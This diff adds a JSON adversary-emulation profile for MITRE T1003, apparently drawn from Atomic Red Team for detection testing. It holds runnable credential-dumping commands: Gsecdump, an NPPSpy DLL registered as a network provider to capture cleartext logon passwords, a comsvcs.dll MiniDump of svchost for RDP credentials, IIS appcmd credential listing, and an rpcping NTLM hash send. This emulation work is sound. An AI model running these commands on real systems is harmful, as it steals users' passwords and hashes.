@@ -1,0 +1,77 @@
+{
+  "profile_id": "profile_t1003",
+  "name": "T1003: OS Credential Dumping",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1003.",
+  "technique_ids": [
+    "T1003"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Gsecdump",
+      "auto_generated_guid": "96345bfc-8ae7-4b6a-80b7-223200f24ef9",
+      "executor": "command_prompt",
+      "command": "\"#{gsecdump_exe}\" -a\n"
+    },
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Credential Dumping with NPPSpy",
+      "auto_generated_guid": "9e2173c0-ba26-4cdf-b0ed-8c54b27e3ad6",
+      "executor": "powershell",
+      "command": "Copy-Item \"PathToAtomicsFolder\\..\\ExternalPayloads\\NPPSPY.dll\" -Destination \"C:\\Windows\\System32\"\n$path = Get-ItemProperty -Path \"HKLM:\\SYSTEM\\CurrentControlSet\\Control\\NetworkProvider\\Order\" -Name PROVIDERORDER\n$UpdatedValue = $Path.PROVIDERORDER + \",NPPSpy\"\nSet-ItemProperty -Path $Path.PSPath -Name \"PROVIDERORDER\" -Value $UpdatedValue\n$rv = New-Item -Path HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NPPSpy -ErrorAction Ignore\n$rv = New-Item -Path HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NPPSpy\\NetworkProvider -ErrorAction Ignore\n$rv = New-ItemProperty -Path HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NPPSpy\\NetworkProvider -Name \"Class\" -Value 2 -ErrorAction Ignore\n$rv = New-ItemProperty -Path HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NPPSpy\\NetworkProvider -Name \"Name\" -Value NPPSpy -ErrorAction Ignore\n$rv = New-ItemProperty -Path HKLM:\\SYSTEM\\CurrentControlSet\\Services\\NPPSpy\\NetworkProvider -Name \"ProviderPath\" -PropertyType ExpandString -Value \"%SystemRoot%\\System32\\NPPSPY.dll\" -ErrorAction Ignore\necho \"[!] Please, logout and log back in. Cleartext password for this account is going to be located in C:\\NPPSpy.txt\""
+    },
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Dump svchost.exe to gather RDP credentials",
+      "auto_generated_guid": "d400090a-d8ca-4be0-982e-c70598a23de9",
+      "executor": "powershell",
+      "command": "$ps = (Get-NetTCPConnection -LocalPort 3389 -State Established -ErrorAction Ignore)\nif($ps){$id = $ps[0].OwningProcess} else {$id = (Get-Process svchost)[0].Id }\nC:\\Windows\\System32\\rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump $id $env:TEMP\\svchost-exe.dmp full\n"
+    },
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Retrieve Microsoft IIS Service Account Credentials Using AppCmd (using list)",
+      "auto_generated_guid": "6c7a4fd3-5b0b-4b30-a93e-39411b25d889",
+      "executor": "powershell",
+      "command": "C:\\Windows\\System32\\inetsrv\\appcmd.exe list apppool /@t:*\nC:\\Windows\\System32\\inetsrv\\appcmd.exe list apppool /@text:*\nC:\\Windows\\System32\\inetsrv\\appcmd.exe list apppool /text:*"
+    },
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Retrieve Microsoft IIS Service Account Credentials Using AppCmd (using config)",
+      "auto_generated_guid": "42510244-5019-48fa-a0e5-66c3b76e6049",
+      "executor": "powershell",
+      "command": "C:\\Windows\\System32\\inetsrv\\appcmd.exe list apppool /config"
+    },
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Dump Credential Manager using keymgr.dll and rundll32.exe",
+      "auto_generated_guid": "84113186-ed3c-4d0d-8a3c-8980c86c1f4a",
+      "executor": "powershell",
+      "command": "rundll32.exe keymgr,KRShowKeyMgr"
+    },
+    {
+      "technique_id": "T1003",
+      "technique_name": "OS Credential Dumping",
+      "name": "Send NTLM Hash with RPC Test Connection",
+      "auto_generated_guid": "0b207037-813c-4444-ac3f-b597cf280a67",
+      "executor": "powershell",
+      "command": "rpcping -s #{server_ip} -e #{custom_port} -a privacy -u NTLM 1>$Null"
+    }
+  ]
+}
